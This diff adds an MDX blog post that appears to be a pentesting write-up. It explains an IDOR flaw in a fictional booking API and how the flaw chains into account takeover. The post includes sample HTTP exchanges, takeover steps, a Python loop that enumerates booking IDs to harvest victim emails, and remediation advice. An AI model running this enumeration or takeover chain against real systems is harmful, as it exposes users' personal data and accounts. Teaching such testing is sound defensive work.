@@ -1,0 +1,108 @@
+---
+title: "IDOR in Booking API Leading to Full Account Takeover"
+description: "A sanitized walkthrough of an IDOR vulnerability found in a booking platform's API, and how it chained into account takeover."
+category: "web-app-pentesting"
+tags: ["idor", "api-security", "access-control"]
+date: 2026-12-05
+severity: "High"
+---
+
+import HttpExchange from '../../components/HttpExchange.astro';
+import SeverityBadge from '../../components/SeverityBadge.astro';
+import CodeBlock from '../../components/CodeBlock.astro';
+import Callout from '../../components/Callout.astro';
+import Collapsible from '../../components/Collapsible.astro';
+
+<SeverityBadge level="High" />
+
+## Summary
+
+While mapping the API of a fictional booking platform, I noticed that the booking detail
+endpoint referenced objects by a sequential numeric identifier with no ownership check on the
+server side. Changing the identifier returned bookings belonging to other users — including
+their email address and phone number. Combined with a password-reset flow keyed on email, this
+chained into full account takeover.
+
+<Callout type="note">
+This walkthrough uses a fictional target (`target.com`) with sanitized data. The methodology
+applies to any API that trusts client-supplied object identifiers.
+</Callout>
+
+## Discovery
+
+Booking IDs appeared sequentially in the response of the "my bookings" endpoint. The simplest
+test was to decrement the identifier and observe what came back:
+
+<HttpExchange
+  request={`GET /api/v2/bookings/10452 HTTP/1.1
+Host: target.com
+Authorization: Bearer <redacted>`}
+  response={`HTTP/1.1 200 OK
+Content-Type: application/json
+
+{ "bookingId": 10452, "user": "victim@example.com", "phone": "+1-555-0100", "hotel": "Seaview Resort" }`}
+/>
+
+The response for a booking the authenticated user did **not** own came back with `200 OK`,
+containing the victim's contact details. No `403`, no tenant scoping.
+
+## Escalation to Account Takeover
+
+The account settings page exposed an email-change endpoint that accepted the *current* email
+plus a new email, without re-authentication. With the victim's email harvested via IDOR, the
+standard reset flow became a takeover primitive:
+
+1. Enumerate booking IDs to collect victim emails.
+2. Trigger "forgot password" for the victim email.
+3. Intercept the reset token via the account's notification preferences page (also readable
+   through the same IDOR), or use the email-change endpoint with data harvested in step 1.
+
+## Automation
+
+A minimal proof-of-concept loop:
+
+<CodeBlock lang="python" filename="idor-poc.py" variant="terminal" showLineNumbers code={`import requests
+
+BASE = "https://target.com/api/v2"
+HEADERS = {"Authorization": "Bearer <redacted>"}
+
+for booking_id in range(10400, 10460):
+    r = requests.get(f"{BASE}/bookings/{booking_id}", headers=HEADERS)
+    if r.status_code == 200:
+        user = r.json().get("user")
+        print(f"[+] booking {booking_id} leaks user: {user}")
+`} />
+
+<Callout type="warning">
+Automated enumeration must be rate-limited and documented in your authorization scope.
+Never run this against a system you do not have explicit written permission to test.
+</Callout>
+
+## Remediation
+
+- Enforce object-level authorization on **every** endpoint that takes an object identifier —
+  ideally via a centralized middleware or policy layer, not per-handler checks.
+- Replace sequential identifiers with non-guessable identifiers (UUIDs) as defense-in-depth —
+  but never as a substitute for authorization.
+- Log and alert on cross-tenant access attempts.
+
+<Collapsible title="Full raw request used during testing">
+<HttpExchange
+  request={`GET /api/v2/bookings/10452 HTTP/1.1
+Host: target.com
+Accept: application/json
+Authorization: Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.<redacted>
+User-Agent: lab-client/1.0`}
+  response={`HTTP/1.1 200 OK
+Content-Type: application/json; charset=utf-8
+X-RateLimit-Remaining: 98
+
+{ "bookingId": 10452, "user": "victim@example.com", "phone": "+1-555-0100" }`}
+/>
+</Collapsible>
+
+## Takeaways
+
+Sequential IDs are extremely common, and object-level authorization is the most frequently
+missed control in API testing. Check every identifier-bearing endpoint early in an engagement —
+the bug class is cheap to find and often chains far beyond information disclosure.
